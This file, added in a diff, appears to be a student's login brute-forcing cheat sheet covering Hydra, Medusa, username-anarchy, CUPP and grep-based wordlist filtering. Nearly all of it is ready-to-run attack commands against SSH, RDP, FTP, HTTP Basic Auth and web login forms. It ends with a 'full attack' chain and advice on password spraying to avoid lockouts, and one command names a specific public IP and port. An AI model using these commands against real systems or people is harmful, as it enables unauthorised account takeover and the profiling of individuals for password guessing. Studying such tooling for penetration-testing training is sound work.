@@ -1,0 +1,204 @@
+hydra [login_options] [password_options] [attack_options] [service_options]
+# the generale command of hydra
+
+hydra -l admin -P /path/to/password_list.txt http://192.168.1.100 http-post-form "/login.php:user=^USER^&pass=^PASS^:F=incorrect"
+# for web form login
+
+hydra -l root -P /path/to/password_list.txt ssh://192.168.1.100
+# we can change ssh to any supported service 
+
+hydra -l root -p toor -M targets.txt ssh
+# to set defrence target with same password
+
+hydra -l admin -P passwords.txt www.example.com http-post-form "/login:user=^USER^&pass=^PASS^:S=302"
+# using POST form S mean success is code 302
+
+hydra -L /usr/share/seclists/Usernames/top-usernames-shortlist.txt -P /usr/share/seclists/Passwords/Common-Credentials/2023-200_most_used_passwords.txt 154.57.164.70 http-get / -s 44820   
+#using simple web login auth
+
+hydra -l administrator -x 6:8:abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789 192.168.1.100 rdp
+# to tell hydra to use 6 to 8 char with letters and numbers on an rdp server
+
+medusa [target_options] [credential_options] -M module [module_options]
+# medusa command structer
+
+medusa -h <IP> -n <PORT> -u sshuser -P 2023-200_most_used_passwords.txt -M ssh -t 3
+# attacking ssh
+
+./username-anarchy Jane Smith > jane_smith_usernames.txt
+# to create a word list
+
+cupp -i
+# to use capp for password interactivly
+
+==================================================================
+LOGIN BRUTE FORCING -- CHEAT SHEET (Hydra, Medusa, Wordlists)
+Format: command(s) first, then a "#" line explaining what it does.
+Replace IP / PORT / USER / PASS / TARGET placeholders with real values.
+==================================================================
+
+
+##################################################################
+# 1. HYDRA -- BASICS
+##################################################################
+
+hydra [login_options] [password_options] [attack_options] [service_options]
+# General syntax shape -- every Hydra command follows this pattern.
+
+hydra -l admin -p toor TARGET ssh
+# Single username, single password.
+
+hydra -L usernames.txt -P passwords.txt TARGET ssh
+# Username list against a password list -- tries every combination.
+
+hydra -L usernames.txt -P passwords.txt -s 2121 -V ftp.example.com ftp
+# -s sets a non-default port, -V shows every attempt as it happens.
+
+hydra -l root -p toor -M targets.txt ssh
+# Same single credential pair tried across MANY hosts (-M = target list).
+
+hydra -L usernames.txt -P passwords.txt TARGET ssh -f
+# -f stops immediately once one valid pair is found.
+
+
+##################################################################
+# 2. HYDRA -- HTTP BASIC AUTH
+##################################################################
+
+hydra -l admin -P passwords.txt www.example.com http-get
+# Brute-forces a classic HTTP Basic Auth popup (not a login form).
+
+hydra -l basic-auth-user -P passwords.txt 127.0.0.1 http-get / -s 81
+# Same idea, custom port and path.
+
+
+##################################################################
+# 3. HYDRA -- WEB LOGIN FORMS (http-post-form)
+##################################################################
+
+hydra [options] TARGET http-post-form "path:params:condition_string"
+# The general shape for any web login form attack.
+
+hydra -l admin -P passwords.txt www.example.com http-post-form "/login:user=^USER^&pass=^PASS^:F=Invalid credentials"
+# ^USER^/^PASS^ are placeholders Hydra fills in on every attempt.
+# F=text -- FAILURE condition: this text appears when the login is WRONG.
+
+hydra -l admin -P passwords.txt www.example.com http-post-form "/login:user=^USER^&pass=^PASS^:S=302"
+# S=302 -- SUCCESS condition instead: this HTTP status means the login WORKED.
+
+hydra -l admin -P passwords.txt www.example.com http-post-form "/login:user=^USER^&pass=^PASS^:S=Dashboard"
+# S=text also works -- here, success = the word "Dashboard" appears in the response.
+
+hydra -L top-usernames-shortlist.txt -P 2023-200_most_used_passwords.txt -f IP -s 5000 http-post-form "/:username=^USER^&password=^PASS^:F=Invalid credentials"
+# A realistic full example: common usernames + common passwords, custom port, stop on first hit.
+
+
+##################################################################
+# 4. HYDRA -- OTHER SERVICES
+##################################################################
+
+hydra -l administrator -x 6:8:abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789 TARGET rdp
+# -x min:max:charset generates passwords ON THE FLY instead of using a wordlist file.
+# Here: 6-8 chars, letters + digits, against RDP.
+
+
+##################################################################
+# 5. MEDUSA -- BASICS
+##################################################################
+
+medusa [target_options] [credential_options] -M module [module_options]
+# General syntax shape.
+
+medusa -h 192.168.0.100 -U usernames.txt -P passwords.txt -M ssh
+# -h = single target host, -M = which protocol module to use.
+
+medusa -H web_servers.txt -U usernames.txt -P passwords.txt -M http -m GET
+# -H = a FILE of target hosts instead of just one.
+
+medusa -h IP -n PORT -u sshuser -P passwords.txt -M ssh -t 3
+# -n = custom port, -u = single username, -t = parallel threads.
+
+medusa -h 127.0.0.1 -u ftpuser -P passwords.txt -M ftp -t 5
+# Same pattern against FTP.
+
+
+##################################################################
+# 6. USERNAME & PASSWORD LIST GENERATION
+##################################################################
+
+git clone https://github.com/urbanadventurer/username-anarchy.git
+cd username-anarchy
+# Get the tool.
+
+./username-anarchy -l
+# Lists every username PATTERN it knows how to generate.
+
+./username-anarchy Jane Smith > jane_smith_usernames.txt
+# Generates realistic username variants (jsmith, jane.smith, smithj...) from a real name.
+
+cupp -i
+# CUPP, interactive mode -- builds a candidate password list by asking about the
+# target: name, birthdate, partner/pet names, company, keywords, leet-speak option.
+
+
+##################################################################
+# 7. MATCHING A WORDLIST TO A PASSWORD POLICY (grep chain)
+##################################################################
+
+wget https://raw.githubusercontent.com/danielmiessler/SecLists/refs/heads/master/Passwords/Common-Credentials/darkweb2017_top-10000.txt
+# Grab a large generic wordlist to start from.
+
+grep -E '^.{8,}$' darkweb2017_top-10000.txt > darkweb2017-minlength.txt
+# Keep only entries with 8+ characters (minimum length policy rule).
+
+grep -E '[A-Z]' darkweb2017-minlength.txt > darkweb2017-uppercase.txt
+# Keep only entries containing at least one uppercase letter.
+
+grep -E '[a-z]' darkweb2017-uppercase.txt > darkweb2017-lowercase.txt
+# Keep only entries containing at least one lowercase letter.
+
+grep -E '[0-9]' darkweb2017-lowercase.txt > darkweb2017-number.txt
+# Keep only entries containing at least one digit.
+
+wc -l darkweb2017-number.txt
+# Count what's left -- often drops from 10,000 down to under 100.
+
+grep -E '^.{6,}$' jane.txt | grep -E '[A-Z]' | grep -E '[a-z]' | grep -E '[0-9]' | grep -E '([!@#$%^&*].*){2,}' > jane-filtered.txt
+# All filters CHAINED in one line: min 6 chars, upper, lower, digit, AND at least
+# two symbols from !@#$%^&* -- matches a stricter policy in a single command.
+
+
+##################################################################
+# 8. PUTTING IT TOGETHER -- FULL ATTACK
+##################################################################
+
+hydra -L jane_smith_usernames.txt -P jane-filtered.txt IP -s PORT -f http-post-form "/:username=^USER^&password=^PASS^:Invalid credentials"
+# The generated username list + the policy-filtered password list, fired at a
+# login form, stopping on the first valid hit.
+
+
+##################################################################
+# QUICK PICKER -- "I have X, I need Y"
+##################################################################
+
+Just an SSH/FTP/RDP service, no web form
+  -> hydra -L users.txt -P pass.txt TARGET SERVICE
+
+A web login FORM, not a popup
+  -> hydra ... http-post-form "/path:fields:F=failure_text_or_S=success_code"
+
+Know the target's real name / personal details
+  -> username-anarchy (usernames) + cupp -i (passwords)
+
+Know the target's password POLICY
+  -> chain grep -E filters to shrink a big wordlist down to only valid candidates
+
+Worried about lockouts
+  -> spray instead: a FEW passwords against MANY users, not many passwords
+     against one user -- and always check the lockout threshold first
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
+
+
